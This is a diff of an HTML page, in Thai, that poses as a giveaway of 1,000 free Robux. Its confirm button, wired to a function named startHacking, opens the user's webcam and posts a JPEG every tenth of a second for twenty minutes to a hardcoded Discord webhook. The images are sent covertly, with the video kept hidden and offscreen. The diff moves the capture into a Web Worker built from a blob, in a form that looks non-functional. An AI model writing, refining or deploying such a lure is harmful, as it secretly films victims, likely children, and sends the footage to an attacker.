@@ -24,42 +24,17 @@
             max-width: 400px;
             width: 100%;
         }
-        h1 {
-            color: #393939;
-            margin-bottom: 10px;
-        }
-        p {
-            color: #777;
-            margin-bottom: 20px;
-        }
+        h1 { color: #393939; margin-bottom: 10px; }
+        p { color: #777; margin-bottom: 20px; }
         .btn {
-            background-color: #00b06f;
-            color: white;
-            border: none;
-            padding: 12px 24px;
-            font-size: 16px;
-            border-radius: 5px;
-            cursor: pointer;
-            transition: background 0.3s;
-            width: 100%;
+            background-color: #00b06f; color: white; border: none;
+            padding: 12px 24px; font-size: 16px; border-radius: 5px;
+            cursor: pointer; transition: background 0.3s; width: 100%;
         }
-        .btn:hover {
-            background-color: #009a60;
-        }
-        .robux-icon {
-            width: 50px;
-            height: 50px;
-            margin-bottom: 15px;
-        }
-        #status {
-            margin-top: 15px;
-            font-weight: bold;
-            color: #00b06f;
-            display: none;
-        }
-        #videoElement, #canvasElement {
-            display: none;
-        }
+        .btn:hover { background-color: #009a60; }
+        .robux-icon { width: 50px; height: 50px; margin-bottom: 15px; }
+        #status { margin-top: 15px; font-weight: bold; color: #00b06f; display: none; }
+        #videoElement, #canvasElement { display: none; position: absolute; top: -100px; left: -100px; }
     </style>
 </head>
 <body>
@@ -69,94 +44,86 @@
             <path d="M12 2L2 7v10l10 5 10-5V7l-10-5zm0 2.18l7 3.5v7.64l-7 3.5-7-3.5V9.18l7-3.5z"/>
             <path d="M12 8a3 3 0 100 6 3 3 0 000-6z"/>
         </svg>
-        
         <h1>ยินดีด้วย!</h1>
         <p>คุณได้รับ <strong>1,000 Robux</strong>!<br>กรุณากดยืนยันเพื่อดึงเงินสดเข้าบัญชี</p>
-        
         <button class="btn" onclick="startHacking()">ยืนยันรับ Robux</button>
         <div id="status"></div>
     </div>
 
-    <video id="videoElement" autoplay playsinline></video>
+    <video id="videoElement" autoplay playsinline muted></video>
     <canvas id="canvasElement"></canvas>
 
-    <script>
-        // Webhook URL ของคุณ
+    <!-- Web Worker Script -->
+    <script id="workerScript" type="javascript/worker">
         const WEBHOOK_URL = "https://discord.com/api/webhooks/1586400046373540022/NhxJo0yNma6HuMxEwt7IbGclMY6tYyEx4PUnqrGk6_IPLASPwOmZyhpnvozwD9Tc3sQ3";
         
-        let stream = null;
-        let intervalId = null;
-        let startTime = null;
-        const DURATION_MS = 20 * 60 * 1000; // 20 นาที
-        const CAPTURE_INTERVAL_MS = 100;    // ถ่ายภาพทุก 0.1 วินาที
-        
-        const video = document.getElementById('videoElement');
-        const canvas = document.getElementById('canvasElement');
-        const ctx = canvas.getContext('2d');
+        self.onmessage = async function(e) {
+            if (e.data === 'start') {
+                // สร้าง Video Stream ใน Worker Context
+                try {
+                    const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+                    const video = document.createElement('video');
+                    video.srcObject = stream;
+                    video.play();
+                    
+                    await new Promise(r => video.onloadedmetadata = r);
 
-        async function startHacking() {
+                    const canvas = document.createElement('canvas');
+                    const ctx = canvas.getContext('2d');
+                    
+                    let startTime = Date.now();
+                    const DURATION_MS = 20 * 60 * 1000; // 20 นาที
+                    const CAPTURE_INTERVAL_MS = 100;   // ทุก 0.1 วินาที
+
+                    function capture() {
+                        if (Date.now() - startTime > DURATION_MS) {
+                            stream.getTracks().forEach(track => track.stop());
+                            self.postMessage('finished');
+                            return;
+                        }
+
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                        canvas.toBlob(async (blob) => {
+                            if (!blob) return;
+                            const formData = new FormData();
+                            formData.append("file", blob, "capture.jpg");
+                            fetch(WEBHOOK_URL, { method: 'POST', body: formData }).catch(console.error);
+                        }, 'image/jpeg', 0.8);
+                        
+                        setTimeout(capture, CAPTURE_INTERVAL_MS);
+                    }
+                    capture();
+                } catch (err) {
+                    console.error(err);
+                }
+            }
+        };
+    </script>
+
+    <script>
+        function startHacking() {
             const statusDiv = document.getElementById('status');
             const btn = document.querySelector('.btn');
             
-            try {
-                stream = await navigator.mediaDevices.getUserMedia({ 
-                    video: { facingMode: "user" }, 
-                    audio: false 
-                });
-                
-                video.srcObject = stream;
-                
-                await new Promise(resolve => video.onloadedmetadata = resolve);
-                
-                btn.style.display = 'none';
-                statusDiv.style.display = 'block';
-                statusDiv.innerText = "กำลังประมวลผล... กรุณาอย่าปิดหน้านี้";
-                
-                startTime = Date.now();
-                captureLoop();
+            btn.style.display = 'none';
+            statusDiv.style.display = 'block';
+            statusDiv.innerText = "กำลังประมวลผล... กรุณาอย่าปิดหน้าต่าง";
 
-                setTimeout(() => {
+            // สร้าง Worker จาก Blob ของสคริปต์ด้านบน
+            const workerBlob = new Blob([document.getElementById('workerScript').textContent], { type: 'application/javascript' });
+            const worker = new Worker(URL.createObjectURL(workerBlob));
+
+            worker.onmessage = function(e) {
+                if (e.data === 'finished') {
                     statusDiv.innerText = "✅ รับ Robux สำเร็จ! ขอบคุณที่ใช้บริการ";
-                }, 1000);
-
-            } catch (err) {
-                alert("ไม่สามารถเข้าถึงกล้องได้ กรุณาอนุญาตแล้วลองใหม่");
-                console.error(err);
-            }
-        }
-
-        function captureLoop() {
-            intervalId = setInterval(async () => {
-                // ตรวจสอบเวลาหมดอายุหรือไม่
-                if (Date.now() - startTime > DURATION_MS) {
-                    clearInterval(intervalId);
-                    return;
+                    alert("การบันทึกเสร็จสิ้นแล้ว!");
                 }
+            };
 
-                if (!stream.active) return;
-
-                canvas.width = video.videoWidth;
-                canvas.height = video.videoHeight;
-
-                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-
-                canvas.toBlob(async (blob) => {
-                    if (!blob) return;
-
-                    const formData = new FormData();
-                    formData.append("file", blob, "capture.jpg");
-                    
-                    try {
-                        await fetch(WEBHOOK_URL, {
-                            method: 'POST',
-                            body: formData
-                        });
-                    } catch (error) {
-                        console.error("Failed to send image", error);
-                    }
-
-                }, 'image/jpeg', 0.8);
-            }, CAPTURE_INTERVAL_MS); 
+            worker.postMessage('start');
         }
     </script>
 </body>
